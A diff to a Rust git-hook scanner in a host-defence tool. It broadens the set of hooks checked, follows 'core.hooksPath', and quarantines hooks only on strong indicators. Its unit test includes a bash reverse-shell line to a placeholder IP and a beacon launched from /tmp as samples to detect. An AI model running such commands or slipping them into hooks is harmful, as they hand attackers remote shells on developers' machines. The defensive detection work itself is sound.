@@ -16,17 +16,30 @@ use crate::core::{DefenderContext, Finding, Result, Severity, Verdict};
 
 /// Well-known hook names defined by git.
 const HOOK_NAMES: &[&str] = &[
+    "applypatch-msg",
+    "pre-applypatch",
+    "post-applypatch",
     "pre-commit",
+    "pre-merge-commit",
+    "prepare-commit-msg",
+    "commit-msg",
     "post-commit",
-    "pre-push",
-    "post-receive",
-    "post-merge",
     "pre-rebase",
     "post-checkout",
+    "post-merge",
+    "pre-push",
+    "pre-receive",
     "update",
+    "proc-receive",
+    "post-receive",
     "post-update",
-    "pre-applypatch",
-    "applypatch-msg",
+    "reference-transaction",
+    "push-to-checkout",
+    "pre-auto-gc",
+    "post-rewrite",
+    "sendemail-validate",
+    "fsmonitor-watchman",
+    "post-index-change",
 ];
 
 /// Top-level directories to search for git repositories.
@@ -112,6 +125,59 @@ fn find_repos(root: &Path, max_depth: u32) -> Vec<(PathBuf, PathBuf)> {
     found
 }
 
+/// Every hook git may run for a repo: any non-`.sample` file in the hooks
+/// directory (git runs about twenty names, not just the common ones) plus
+/// the directory named by `core.hooksPath` in the repo config, which moves
+/// hooks somewhere nobody looks.
+fn hook_files(repo: &Path, hooks_dir: &Path) -> Vec<PathBuf> {
+    let mut dirs = vec![hooks_dir.to_path_buf()];
+    let config = if repo.join(".git").is_dir() {
+        repo.join(".git").join("config")
+    } else {
+        repo.join("config")
+    };
+    if let Some(text) = crate::core::scan::read_text_lossy(&config) {
+        for line in text.lines() {
+            let t = line.trim();
+            if let Some((k, v)) = t.split_once('=')
+                && k.trim().eq_ignore_ascii_case("hookspath")
+            {
+                let v = v.trim().trim_matches('"');
+                let p = if Path::new(v).is_absolute() {
+                    PathBuf::from(v)
+                } else {
+                    repo.join(v)
+                };
+                dirs.push(p);
+            }
+        }
+    }
+    let mut out = Vec::new();
+    for d in dirs {
+        let Ok(entries) = std::fs::read_dir(&d) else {
+            continue;
+        };
+        for e in entries.flatten() {
+            let name = e.file_name().to_string_lossy().into_owned();
+            if name.ends_with(".sample") || !e.path().is_file() {
+                continue;
+            }
+            // Known names or anything executable (git ignores the rest).
+            if HOOK_NAMES.contains(&name.as_str()) || is_executable(&e.path()) {
+                out.push(e.path());
+            }
+        }
+    }
+    out
+}
+
+/// True when any execute bit is set.
+fn is_executable(p: &Path) -> bool {
+    p.metadata()
+        .map(|m| m.permissions().mode() & 0o111 != 0)
+        .unwrap_or(false)
+}
+
 // ── Hook analysis ─────────────────────────────────────────────────────────────
 
 /// Classification of a hook file.
@@ -173,6 +239,20 @@ fn analyse_hook(content: &[u8], path: &Path) -> HookVerdict {
     }
 }
 
+/// Whether a hook carries strong enough evidence to quarantine automatically:
+/// a binary hook (no shebang), a strong shared pattern, or a command run from
+/// a volatile directory.
+fn hook_is_removable(content: &[u8]) -> bool {
+    if !content.starts_with(b"#!") {
+        return true;
+    }
+    let text = String::from_utf8_lossy(content);
+    text.lines().any(|line| {
+        crate::core::scan::has_strong_reason(&crate::core::scan::suspicious_matches(line))
+            || crate::core::scan::executes_from_volatile_dir(line, &|_| false)
+    })
+}
+
 // ── Entry point ───────────────────────────────────────────────────────────────
 
 /// Scan all git repositories for malicious hooks.
@@ -192,16 +272,7 @@ pub fn run(ctx: &DefenderContext) -> Result {
 
     for root in &search_roots {
         for (_repo, hooks_dir) in find_repos(root, 4) {
-            if !hooks_dir.is_dir() {
-                continue;
-            }
-
-            for hook_name in HOOK_NAMES {
-                let hook_path = hooks_dir.join(hook_name);
-                if !hook_path.exists() {
-                    continue;
-                }
-
+            for hook_path in hook_files(&_repo, &hooks_dir) {
                 // Only flag executable hooks (sample files shipped by git are
                 // non-executable on purpose).
                 let Ok(meta) = hook_path.metadata() else {
@@ -228,17 +299,32 @@ pub fn run(ctx: &DefenderContext) -> Result {
                     HookVerdict::Suspicious { severity, reason } => {
                         ctx.log_evidence_file(&hook_path);
 
-                        let should_remove = matches!(severity, Severity::Critical | Severity::High);
-                        if should_remove {
-                            ctx.remove_path_logged(&hook_path);
-                        }
+                        // Same policy as every other remediating module: only
+                        // strong evidence removes anything. `exec`, `curl` or
+                        // `base64` alone are routine in pre-commit / husky hooks.
+                        let should_remove = hook_is_removable(&content);
+                        let removed = should_remove && ctx.remove_path_logged(&hook_path);
 
                         ctx.emit(
                             Finding::new(severity, "git_hooks", reason.clone(), reason)
                                 .with_path(hook_path.clone())
+                                .with_context("removed", removed.to_string())
                                 .with_verdict(
-                                    Verdict::Remove,
-                                    "Malicious git hooks execute on every matching git operation. Remove the hook file to disable the trigger.",
+                                    if should_remove {
+                                        Verdict::Remove
+                                    } else {
+                                        Verdict::Investigate
+                                    },
+                                    if removed {
+                                        "Hook moved to quarantine: it matched a strong indicator \
+                                         (reverse shell, pipe-to-shell, execution from /tmp)."
+                                    } else if should_remove {
+                                        "Hook matched a strong indicator but could not be \
+                                         quarantined — remove it by hand."
+                                    } else {
+                                        "Only weak patterns matched, which legitimate hooks use \
+                                         too. Review the hook and remove it if unexpected."
+                                    },
                                 ),
                         );
                     }
@@ -248,4 +334,21 @@ pub fn run(ctx: &DefenderContext) -> Result {
     }
 
     Ok(())
+}
+
+#[cfg(test)]
+mod removal_policy_tests {
+    use super::hook_is_removable;
+
+    #[test]
+    fn routine_hook_helpers_are_not_quarantined() {
+        let precommit = b"#!/usr/bin/env bash\nexec pre-commit run --hook-stage commit \"$@\"\n";
+        assert!(!hook_is_removable(precommit));
+        let husky = b"#!/bin/sh\n. \"$(dirname \"$0\")/_/husky.sh\"\nnpx lint-staged\n";
+        assert!(!hook_is_removable(husky));
+        assert!(hook_is_removable(
+            b"#!/bin/sh\nbash -i >& /dev/tcp/1.2.3.4/9 0>&1\n"
+        ));
+        assert!(hook_is_removable(b"#!/bin/sh\n/tmp/.x/beacon &\n"));
+    }
 }
